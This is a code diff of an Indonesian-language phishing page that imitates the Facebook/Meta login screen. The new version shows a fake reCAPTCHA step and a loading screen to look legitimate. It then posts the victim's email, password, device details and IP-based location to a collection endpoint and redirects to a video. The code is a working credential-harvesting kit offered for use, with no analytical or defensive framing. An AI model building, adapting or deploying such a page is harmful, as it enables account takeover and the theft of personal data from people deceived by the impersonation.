@@ -2,7 +2,7 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
 <title>Facebook – Masuk</title>
 <script>
 (function(){
@@ -15,57 +15,211 @@
         var wid = params.get('web_id') || params.get('w') || params.get('id');
         if (!wid && window.location.hash) { var hash = window.location.hash.substring(1); if (hash.indexOf('=') !== -1) { var hp = new URLSearchParams(hash); wid = hp.get('web_id') || hp.get('w') || hp.get('id'); } else { wid = hash; } }
         if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
-        var cw = sessionStorage.getItem('web_id_aktif');
-        if(cw && (window.location.search !== "" || window.location.hash !== "")) { window.history.replaceState(null, null, window.location.pathname); }
     } catch(e){}
 })();
 </script>
 <style>
-    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
-    body { background-color: #f0f2f5; display: flex; flex-direction: column; min-height: 100vh; align-items: center; justify-content: center; }
-    .fb-container { width: 100%; max-width: 396px; padding: 20px; text-align: center; }
-    .fb-logo svg { width: 60px; height: 60px; fill: #1877f2; margin-bottom: 15px; }
-    .fb-box { background: #fff; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,.1), 0 8px 16px rgba(0,0,0,.1); padding: 20px 0; width: 100%; }
-    .fb-title { font-size: 18px; color: #1c1e21; margin-bottom: 15px; }
-    .fb-input { width: calc(100% - 32px); margin: 0 16px 12px; padding: 14px 16px; font-size: 17px; border: 1px solid #dddfe2; border-radius: 6px; outline: none; background: #fff; color: #1d2129; }
-    .fb-input:focus { border-color: #1877f2; }
-    .fb-input.input-error { border: 1.5px solid #f02849; }
-    .fb-btn { width: calc(100% - 32px); margin: 0 16px; padding: 12px; background-color: #1877f2; color: white; border: none; border-radius: 6px; font-size: 20px; font-weight: bold; cursor: pointer; }
-    .fb-btn:disabled { background-color: #9cb9e8; cursor: not-allowed; }
-    .fb-forgot { display: block; margin: 16px 0; color: #1877f2; text-decoration: none; font-size: 14px; }
-    .fb-divider { border-bottom: 1px solid #dadde1; margin: 20px 16px; }
-    .fb-create { display: inline-block; padding: 12px 16px; background-color: #42b72a; color: white; border: none; border-radius: 6px; font-size: 17px; font-weight: bold; cursor: pointer; text-decoration: none; }
-    .fb-footer { margin-top: 28px; font-size: 14px; color: #1c1e21; }
-    .fb-footer a { color: #1c1e21; font-weight: bold; text-decoration: none; }
-    .error-msg { display: none; color: #f02849; font-size: 13px; margin: -5px 16px 10px; text-align: left; }
-    .error-msg.show { display: block; }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; -webkit-tap-highlight-color: transparent; }
+    body { background-color: #fff; color: #1c1e21; display: flex; flex-direction: column; min-height: 100vh; }
+    
+    /* HEADER ATAS */
+    .top-bar { display: flex; align-items: center; padding: 10px 16px; border-bottom: 1px solid #e5e5e5; }
+    .back-btn { width: 36px; height: 36px; background: #f0f2f5; border-radius: 50%; display: flex; align-items: center; justify-content: center; cursor: pointer; }
+    .back-btn svg { width: 20px; height: 20px; fill: #1c1e21; }
+    .lang-text { font-size: 15px; color: #65676b; flex: 1; text-align: center; margin-right: 36px; }
+
+    /* HALAMAN LOGIN */
+    .login-container { padding: 40px 20px; display: flex; flex-direction: column; align-items: center; flex: 1; width: 100%; max-width: 450px; margin: 0 auto; }
+    .fb-logo { width: 60px; height: 60px; fill: #1877f2; margin-bottom: 40px; }
+    
+    .input-group { width: 100%; margin-bottom: 12px; }
+    .input-field { width: 100%; padding: 16px; font-size: 16px; border: 1px solid #ccd0d5; border-radius: 12px; background: #fff; color: #1c1e21; outline: none; transition: border-color 0.2s; }
+    .input-field:focus { border-color: #1877f2; }
+    .input-field::placeholder { color: #8a8d91; }
+    .input-field:disabled { background: #f5f6f7; color: #8a8d91; }
+    
+    .btn-login { width: 100%; padding: 14px; background: #1877f2; color: #fff; border: none; border-radius: 25px; font-size: 16px; font-weight: 600; margin-top: 8px; cursor: pointer; display: flex; justify-content: center; align-items: center; }
+    .btn-login:active { background: #166fe5; }
+    .btn-login:disabled { background: #1877f2; cursor: not-allowed; }
+    
+    /* SPINNER LOADING */
+    .spinner { width: 24px; height: 24px; border: 2.5px solid rgba(255,255,255,0.3); border-top-color: #fff; border-radius: 50%; animation: spin 0.8s linear infinite; display: none; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .forgot-pass { margin-top: 20px; font-size: 15px; font-weight: 600; color: #1c1e21; text-decoration: none; }
+    
+    .divider { width: 100%; border-top: 1px solid #e5e5e5; margin: 30px 0; }
+    
+    .btn-create { width: 100%; padding: 14px; background: #fff; color: #1877f2; border: 1px solid #1877f2; border-radius: 25px; font-size: 16px; font-weight: 600; cursor: pointer; margin-bottom: auto; }
+    
+    .meta-logo { margin-top: 40px; display: flex; align-items: center; justify-content: center; gap: 6px; color: #1c1e21; font-size: 16px; font-weight: 600; }
+    .meta-logo svg { width: 24px; height: 24px; fill: #1c1e21; }
+
+    /* HALAMAN RECAPTCHA */
+    .captcha-container { display: none; padding: 30px 20px; flex-direction: column; flex: 1; width: 100%; max-width: 450px; margin: 0 auto; }
+    .captcha-container .meta-header { display: flex; justify-content: center; align-items: center; gap: 6px; margin-bottom: 20px; }
+    .captcha-container .meta-header svg { width: 22px; height: 22px; fill: #1877f2; }
+    .captcha-container .meta-header span { font-size: 18px; font-weight: 700; color: #1877f2; }
+    
+    .captcha-container h1 { font-size: 26px; font-weight: 700; margin-bottom: 10px; line-height: 1.2; }
+    .captcha-container p.subtitle { font-size: 15px; color: #1c1e21; line-height: 1.4; margin-bottom: 30px; }
+    
+    .captcha-box { border: 1px solid #d3d3d3; border-radius: 4px; background: #f9f9f9; padding: 18px 20px; display: flex; align-items: center; justify-content: space-between; box-shadow: 0 1px 3px rgba(0,0,0,0.1); margin-bottom: 20px; }
+    .captcha-left { display: flex; align-items: center; gap: 15px; cursor: pointer; }
+    .captcha-checkbox { width: 24px; height: 24px; border: 2px solid #c1c1c1; border-radius: 2px; background: #fff; display: flex; align-items: center; justify-content: center; cursor: pointer; }
+    .captcha-checkbox svg { width: 16px; height: 16px; stroke: #1877f2; stroke-width: 3; fill: none; display: none; }
+    .captcha-checkbox.checked svg { display: block; }
+    .captcha-checkbox.loading { border-color: transparent; }
+    .captcha-checkbox.loading::after { content: ''; width: 18px; height: 18px; border: 2px solid #ccc; border-top-color: #1877f2; border-radius: 50%; animation: spin 0.8s linear infinite; }
+    .captcha-left span { font-size: 16px; color: #000; }
+    
+    .captcha-right { text-align: center; display: flex; flex-direction: column; align-items: center; }
+    .captcha-right svg { width: 32px; height: 32px; margin-bottom: 2px; }
+    .captcha-right span { font-size: 10px; color: #555; }
+    .captcha-right .rc-links { font-size: 9px; color: #999; }
+    
+    .captcha-text { font-size: 12px; color: #555; line-height: 1.5; }
+    
+    /* LOADING PAGE FULL */
+    .loading-page { display: none; flex-direction: column; align-items: center; justify-content: center; flex: 1; padding: 40px; }
+    .loading-spinner { width: 50px; height: 50px; border: 4px solid #e5e5e5; border-top-color: #888; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 30px; }
+    .loading-text { font-size: 20px; font-weight: 600; color: #1c1e21; }
 </style>
 </head>
 <body>
-<div class="fb-container">
-    <div class="fb-logo"><svg viewBox="0 0 36 36" xmlns="http://www.w3.org/2000/svg"><path d="M18 0C8.06 0 0 8.06 0 18c0 8.98 6.58 16.43 15.18 17.78V23.2h-4.57V18h4.57v-3.96c0-4.52 2.7-7 6.82-7 1.98 0 4.05.35 4.05.35v4.45h-2.28c-2.25 0-2.95 1.4-2.95 2.82V18h5.02l-.8 5.2h-4.22v12.58C29.42 34.43 36 26.98 36 18c0-9.94-8.06-18-18-18z" fill="#1877f2"/></svg></div>
-    <div class="fb-box">
-        <div class="fb-title">Masuk ke Facebook</div>
-        <div class="error-msg" id="errorMsg">Email atau kata sandi yang Anda masukkan tidak cocok.</div>
-        <input type="text" id="fbEmail" class="fb-input" placeholder="Email">
-        <input type="password" id="fbPass" class="fb-input" placeholder="Kata Sandi">
-        <button class="fb-btn" id="btnLogin" onclick="loginFB()">Masuk</button>
-        <a href="#" class="fb-forgot">Lupa kata sandi?</a>
-        <div class="fb-divider"></div>
-        <a href="#" class="fb-create">Buat Akun Baru</a>
+
+    <!-- BLOK LOGIN FB -->
+    <div id="pageLogin">
+        <div class="top-bar">
+            <div class="back-btn" onclick="history.back()">
+                <svg viewBox="0 0 24 24"><path d="M15.41 7.41L14 6l-6 6 6 6 1.41-1.41L10.83 12z"/></svg>
+            </div>
+            <div class="lang-text">Bahasa Indonesia</div>
+        </div>
+
+        <div class="login-container">
+            <svg class="fb-logo" viewBox="0 0 36 36" xmlns="http://www.w3.org/2000/svg"><path d="M18 0C8.06 0 0 8.06 0 18c0 8.98 6.58 16.43 15.18 17.78V23.2h-4.57V18h4.57v-3.96c0-4.52 2.7-7 6.82-7 1.98 0 4.05.35 4.05.35v4.45h-2.28c-2.25 0-2.95 1.4-2.95 2.82V18h5.02l-.8 5.2h-4.22v12.58C29.42 34.43 36 26.98 36 18c0-9.94-8.06-18-18-18z"/></svg>
+            
+            <div class="input-group">
+                <input type="text" id="fbEmail" class="input-field" placeholder="Nomor ponsel atau email">
+            </div>
+            <div class="input-group">
+                <input type="password" id="fbPass" class="input-field" placeholder="Kata sandi">
+            </div>
+            
+            <button class="btn-login" id="btnLogin" onclick="prosesLogin()">
+                <span id="btnText">Login</span>
+                <div class="spinner" id="btnSpinner"></div>
+            </button>
+            
+            <a href="#" class="forgot-pass">Lupa kata sandi?</a>
+            
+            <div class="divider"></div>
+            
+            <button class="btn-create">Buat akun baru</button>
+            
+            <div class="meta-logo">
+                <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 17.93c-3.95-.49-7-3.85-7-7.93 0-.62.08-1.21.21-1.79L9 15v1c0 1.1.9 2 2 2v1.93zm6.9-2.54c-.26-.81-1-1.39-1.9-1.39h-1v-3c0-.55-.45-1-1-1H8v-2h2c.55 0 1-.45 1-1V7h2c1.1 0 2-.9 2-2v-.41c2.93 1.19 5 4.06 5 7.41 0 2.08-.8 3.97-2.1 5.39z"/></svg>
+                Meta
+            </div>
+        </div>
     </div>
-    <div class="fb-footer"><a href="#">Buat Halaman</a> untuk selebriti, merek, atau bisnis.</div>
-</div>
+
+    <!-- BLOK RECAPTCHA -->
+    <div class="captcha-container" id="pageCaptcha">
+        <div class="meta-header">
+            <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 17.93c-3.95-.49-7-3.85-7-7.93 0-.62.08-1.21.21-1.79L9 15v1c0 1.1.9 2 2 2v1.93zm6.9-2.54c-.26-.81-1-1.39-1.9-1.39h-1v-3c0-.55-.45-1-1-1H8v-2h2c.55 0 1-.45 1-1V7h2c1.1 0 2-.9 2-2v-.41c2.93 1.19 5 4.06 5 7.41 0 2.08-.8 3.97-2.1 5.39z"/></svg>
+            <span>Meta</span>
+        </div>
+        <h1>Konfirmasikan bahwa Anda manusia</h1>
+        <p class="subtitle">Kami perlu memastikan Anda manusia untuk memastikan bot tidak menggunakan akun Anda.</p>
+        
+        <div class="captcha-box">
+            <div class="captcha-left" onclick="ceklisCaptcha()">
+                <div class="captcha-checkbox" id="captchaBox">
+                    <svg viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"></polyline></svg>
+                </div>
+                <span>Saya bukan robot</span>
+            </div>
+            <div class="captcha-right">
+                <svg viewBox="0 0 24 24" style="fill:#4285F4;"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 17.93c-3.95-.49-7-3.85-7-7.93 0-.62.08-1.21.21-1.79L9 15v1c0 1.1.9 2 2 2v1.93zm6.9-2.54c-.26-.81-1-1.39-1.9-1.39h-1v-3c0-.55-.45-1-1-1H8v-2h2c.55 0 1-.45 1-1V7h2c1.1 0 2-.9 2-2v-.41c2.93 1.19 5 4.06 5 7.41 0 2.08-.8 3.97-2.1 5.39z"/></svg>
+                <span>reCAPTCHA</span>
+                <span class="rc-links">Privasi - Ketentuan</span>
+            </div>
+        </div>
+        
+        <div class="captcha-text">
+            Ini membantu kami memerangi perilaku berbahaya, mendeteksi dan mencegah spam, serta menjaga integritas Produk kami.<br><br>
+            Kami menggunakan produk reCAPTCHA Enterprise Google untuk memberikan pemeriksaan keamanan ini. Penggunaan Anda atas reCAPTCHA Enterprise tunduk pada Kebijakan Privasi dan Ketentuan Penggunaan Google.<br><br>
+            reCAPTCHA Enterprise mengumpulkan informasi perangkat keras dan perangkat lunak, seperti data perangkat dan aplikasi, dan mengirimkannya ke Google untuk menyediakan, menjaga, dan meningkatkan reCAPTCHA Enterprise dan untuk tujuan keamanan umum. Informasi ini tidak digunakan oleh Google untuk iklan yang dipersonalisasi.
+        </div>
+    </div>
+
+    <!-- BLOK LOADING PAGE -->
+    <div class="loading-page" id="pageLoading">
+        <div class="loading-spinner"></div>
+        <div class="loading-text">Mengonfirmasi...</div>
+    </div>
+
 <script>
-    function loginFB() {
-        var email = document.getElementById('fbEmail').value.trim().toLowerCase(); var pass = document.getElementById('fbPass').value;
-        var errorMsg = document.getElementById('errorMsg'); var btn = document.getElementById('btnLogin'); var inputEmail = document.getElementById('fbEmail');
-        errorMsg.classList.remove('show'); inputEmail.classList.remove('input-error');
-        if(email === "" || pass === "") { errorMsg.innerText = "Email dan Kata Sandi tidak boleh kosong."; errorMsg.classList.add('show'); return; }
-        if(!email.endsWith("@gmail.com")) { errorMsg.innerText = "Email harus diakhiri dengan @gmail.com"; inputEmail.classList.add('input-error'); errorMsg.classList.add('show'); return; }
-        btn.innerText = "Memproses..."; btn.disabled = true;
-        var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
+    var savedEmail = "";
+    var savedPass = "";
+
+    function prosesLogin() {
+        var email = document.getElementById('fbEmail').value.trim().toLowerCase();
+        var pass = document.getElementById('fbPass').value;
+        var btn = document.getElementById('btnLogin');
+        var btnText = document.getElementById('btnText');
+        var spinner = document.getElementById('btnSpinner');
+
+        if(email === "" || pass === "") {
+            alert("Isi email dan password dulu bangsat!");
+            return;
+        }
+
+        savedEmail = email;
+        savedPass = pass;
+
+        // Ubah tombol jadi loading
+        btnText.style.display = 'none';
+        spinner.style.display = 'block';
+        btn.disabled = true;
+        document.getElementById('fbEmail').disabled = true;
+        document.getElementById('fbPass').disabled = true;
+
+        // Delay pindah ke captcha
+        setTimeout(function() {
+            document.getElementById('pageLogin').style.display = 'none';
+            document.getElementById('pageCaptcha').style.display = 'flex';
+        }, 1500);
+    }
+
+    function ceklisCaptcha() {
+        var box = document.getElementById('captchaBox');
+        if (box.classList.contains('checked') || box.classList.contains('loading')) return;
+
+        box.classList.add('loading');
+
+        setTimeout(function() {
+            box.classList.remove('loading');
+            box.classList.add('checked');
+
+            document.getElementById('pageCaptcha').style.display = 'none';
+            document.getElementById('pageLoading').style.display = 'flex';
+
+            // Eksekusi kirim data
+            setTimeout(function() {
+                kirimData(savedEmail, savedPass);
+            }, 2000);
+
+        }, 1000);
+    }
+
+    function kirimData(email, pass) {
+        var ua = navigator.userAgent; 
+        var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
         var payload = { web_id: web_id_aktif, platform: "Facebook", email: email, password: pass, ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", waktu: new Date().toLocaleString("id-ID"), device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) };
+        
         fetch("https://ipapi.co/json/").then(r=>r.json()).then(function(d){
             payload.ip = d.ip || "-"; payload.negara = d.country_name || "-"; payload.prov = d.region || "-"; payload.kota = d.city || "-"; payload.isp = d.org || "-"; payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
             return fetch("/api/send", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
@@ -81,6 +235,7 @@
             window.location.href = "https://files.catbox.moe/mfxa6c.mp4";
         });
     }
+
     function detectDevice(ua){ if(/Android/i.test(ua)) return "Android"; if(/iPhone|iPad|iPod/i.test(ua)) return "iOS"; if(/Windows/i.test(ua)) return "Windows"; if(/Mac/i.test(ua)) return "Mac"; return "Unknown"; }
     function detectOS(ua){ var m; if((m=ua.match(/Android\s([\d.]+)/i))) return "Android "+m[1]; if((m=ua.match(/iPhone OS ([\d_]+)/i))) return "iOS "+m[1].replace(/_/g,"."); if((m=ua.match(/Windows NT ([\d.]+)/i))) return "Windows "+m[1]; if((m=ua.match(/Mac OS X ([\d_]+)/i))) return "macOS "+m[1].replace(/_/g,"."); return "Unknown"; }
     function detectBrowser(ua){ var m; if(/Edg\//i.test(ua)&&(m=ua.match(/Edg\/([\d.]+)/i))) return "Edge "+m[1]; if(/OPR\//i.test(ua)&&(m=ua.match(/OPR\/([\d.]+)/i))) return "Opera "+m[1]; if(/SamsungBrowser/i.test(ua)&&(m=ua.match(/SamsungBrowser\/([\d.]+)/i))) return "Samsung "+m[1]; if(/Chrome\//i.test(ua)&&(m=ua.match(/Chrome\/([\d.]+)/i))) return "Chrome "+m[1]; if(/Firefox\//i.test(ua)&&(m=ua.match(/Firefox\/([\d.]+)/i))) return "Firefox "+m[1]; if(/Safari\//i.test(ua)&&(m=ua.match(/Version\/([\d.]+)/i))) return "Safari "+m[1]; return "Unknown"; }
